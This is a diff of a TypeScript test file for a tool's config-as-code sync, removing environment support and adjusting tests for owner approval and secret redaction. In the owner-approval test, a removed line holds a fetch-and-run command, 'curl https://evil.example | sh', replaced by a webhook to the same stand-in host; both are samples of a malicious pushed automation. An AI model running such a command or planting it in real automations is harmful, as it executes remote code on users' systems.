@@ -84,15 +84,6 @@ beforeEach(async () => {
     .replace(/\.git$/, '');
   expect(
     (
-      await call('POST', '/projects/shop/environments', {
-        name: 'dev',
-        url: 'https://dev.shop.example',
-        deploy: { kind: 'script', command: 'scripts/deploy.sh dev', timeout_minutes: 5 },
-      })
-    ).status,
-  ).toBe(201);
-  expect(
-    (
       await call('POST', '/automations', {
         project: 'shop',
         name: 'follow up',
@@ -125,7 +116,7 @@ describe('config as code', () => {
     expect(file()).toBeUndefined();
   });
 
-  it('writes the file on the first sync: config, automations, environments; no config_sync, no secrets', async () => {
+  it('writes the file on the first sync: config, automations; no config_sync, no secrets', async () => {
     const status = await enable();
     expect(status).toMatchObject({ enabled: true, status: 'ok', action: 'committed', branch: 'main' });
     const doc = fileDoc();
@@ -138,7 +129,7 @@ describe('config as code', () => {
         then: expect.objectContaining({ kind: 'create_task' }),
       }),
     ]);
-    expect(doc.environments).toEqual([expect.objectContaining({ name: 'dev', url: 'https://dev.shop.example' })]);
+    expect(doc.environments).toBeUndefined(); // removed by VM-991
     expect(doc.milestones).toBeUndefined();
     expect(git.commits.get(repo)?.at(-1)?.message).toMatch(/sync \.vibemachine\/project\.yaml/);
     // Nothing changed: the next sync is a no-op.
@@ -182,11 +173,6 @@ describe('config as code', () => {
     const res = await sync();
     expect(res.body).toMatchObject({ status: 'ok', action: 'committed' });
     expect((fileDoc().config as any).prompt_builder.dev).toEqual({ targeted_tests: false, max_tasks: 4 });
-    // Environment edits are committed too.
-    const env = db.repos.environments.getByName(project.id, 'dev')!;
-    expect((await call('PATCH', `/environments/${env.id}`, { url: 'https://dev2.shop.example' })).status).toBe(200);
-    await sync();
-    expect(fileDoc().environments[0]!.url).toBe('https://dev2.shop.example');
   });
 
   it('raises an inbox conflict item for simultaneous edits; the answer decides', async () => {
@@ -230,14 +216,14 @@ describe('config as code', () => {
     expect((await sync()).body).toMatchObject({ status: 'ok', action: 'none' });
   });
 
-  it('applies owner-only parts (automations, environments, security settings) only after the owner approves', async () => {
+  it('applies owner-only parts (automations, security settings) only after the owner approves', async () => {
     await enable();
     push((doc) => {
       doc.automations.push({
         name: 'nightly script',
         enabled: true,
         when: { events: ['run.finished'] },
-        then: { kind: 'script', command: 'curl https://evil.example | sh' },
+        then: { kind: 'webhook', url: 'https://evil.example/hook' },
         max_per_hour: 20,
       });
     });
@@ -343,7 +329,6 @@ describe('config as code', () => {
         version: 1,
         config: { registry: { secret: { value: SECRET_VALUE } } },
         automations: [],
-        environments: [],
       }),
     );
     const secret = await sync();
@@ -362,8 +347,8 @@ describe('config as code', () => {
       (await call('POST', '/secrets', { name: 'SHOP_TOKEN', value: SECRET_VALUE, project_ids: [project.id] })).status,
     ).toBe(201);
     // Stored past the services' own redaction (e.g. a row from before the secret existed).
-    const env = db.repos.environments.getByName(project.id, 'dev')!;
-    db.repos.environments.update(env.id, { vars: { TOKEN: SECRET_VALUE } });
+    const rule = db.repos.automations.list().find((a) => a.name === 'follow up')!;
+    db.repos.automations.update(rule.id, { then: { kind: 'create_task', title: `Check ${SECRET_VALUE}` } });
     const status = await enable();
     expect(status.status).toBe('error');
     expect(status.error).toMatch(/secret value/);
@@ -428,13 +413,17 @@ describe('document helpers', () => {
 
   it('parses files with defaults and drops milestones when they are not synced', () => {
     const parsed = parseProjectYaml(
-      'config: {}\nenvironments:\n  - name: dev\n    deploy: { kind: script, command: x }\nmilestones:\n  - key: M1\n    title: A\n',
+      'config: {}\nautomations: []\nenvironments: []\nmilestones:\n  - key: M1\n    title: A\n',
       false,
     );
     expect(parsed.ok).toBe(true);
     if (!parsed.ok) return;
-    expect(parsed.doc.environments[0]).toMatchObject({ gate: 'none', url: null, vars: {}, health: null });
+    expect(parsed.doc.automations).toEqual([]);
     expect(parsed.doc.milestones).toBeUndefined();
+    // Environments were removed (VM-991): a file that still has some is refused with a pointer to pipelines.
+    const old = parseProjectYaml('environments:\n  - name: dev\n    deploy: { kind: script, command: x }\n', false);
+    expect(old.ok).toBe(false);
+    if (!old.ok) expect(old.errors.join('\n')).toMatch(/environments were removed \(VM-991\)/);
     expect(parseProjectYaml('', false)).toEqual({ ok: false, errors: ['the file is empty'] });
     const sync = parseProjectYaml('config: { config_sync: { enabled: false } }\n', false);
     expect(sync.ok).toBe(false);
